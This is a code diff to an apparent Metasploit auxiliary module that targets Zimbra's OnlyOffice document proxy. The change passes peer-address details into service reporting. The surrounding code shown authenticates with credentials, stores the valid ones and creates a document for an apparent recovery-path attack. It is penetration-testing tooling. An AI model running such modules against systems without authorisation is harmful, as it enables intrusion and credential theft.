@@ -156,7 +156,7 @@ class MetasploitModule < Msf::Auxiliary
     result = zimbra_onlyoffice_authenticate(username, password)
     return result unless result[:status] == :success
 
-    report_soap_service(nil)
+    report_soap_service(nil, peerinfo: result[:peerinfo])
     zimbra_store_valid_credential(reporting, user: username, private: password, proof: result[:http_code], peerinfo: result[:peerinfo])
     result
   end
@@ -170,7 +170,7 @@ class MetasploitModule < Msf::Auxiliary
     return info unless info[:status] == :success
     return { status: :malformed, reason: 'GetInfoResponse omitted the original mailbox UUID' } unless zimbra_account_uuid?(info[:id])
 
-    report_soap_service(info[:version])
+    report_soap_service(info[:version], peerinfo: authentication[:peerinfo])
     @owned_document = { name: "#{Rex::Text.rand_text_hex(24).downcase}.docx", data: zimbra_onlyoffice_docx(Rex::Text.rand_text_alphanumeric(32)) }
     created = zimbra_onlyoffice_create_recoverable_document(
       @auth_token, state: @owned_document, account: info[:name], account_uuid: info[:id], service: @onlyoffice_service
@@ -252,16 +252,16 @@ class MetasploitModule < Msf::Auxiliary
     zimbra_onlyoffice_recovery_target
   end
 
-  def report_soap_service(version)
-    report_application_service('zimbra-soap', normalize_uri(target_uri.path, 'service', 'soap'), version ? "Zimbra SOAP API #{version}" : 'Zimbra SOAP API')
+  def report_soap_service(version, peerinfo: nil)
+    report_application_service('zimbra-soap', normalize_uri(target_uri.path, 'service', 'soap'), version ? "Zimbra SOAP API #{version}" : 'Zimbra SOAP API', host: zimbra_soap_peer_address(peerinfo) || rhost)
   end
 
   def report_onlyoffice_service(version)
     @onlyoffice_service = report_application_service('zimbra-onlyoffice', normalize_uri(target_uri.path, 'zdocument'), version ? "Zimbra OnlyOffice proxy; Zimbra #{version}" : 'Zimbra OnlyOffice proxy')
   end
 
-  def report_application_service(service_name, path, info)
-    common = { host: rhost, port: rport, proto: 'tcp' }
+  def report_application_service(service_name, path, info, host: rhost)
+    common = { host: host, port: rport, proto: 'tcp' }
     tcp = common.merge(name: 'tcp', parents: nil)
     web = ssl ? common.merge(name: 'https', parents: common.merge(name: 'ssl', parents: tcp)) : common.merge(name: 'http', parents: tcp)
     report_service(common.merge(name: service_name, info: info, resource: { uri: path }, parents: web))
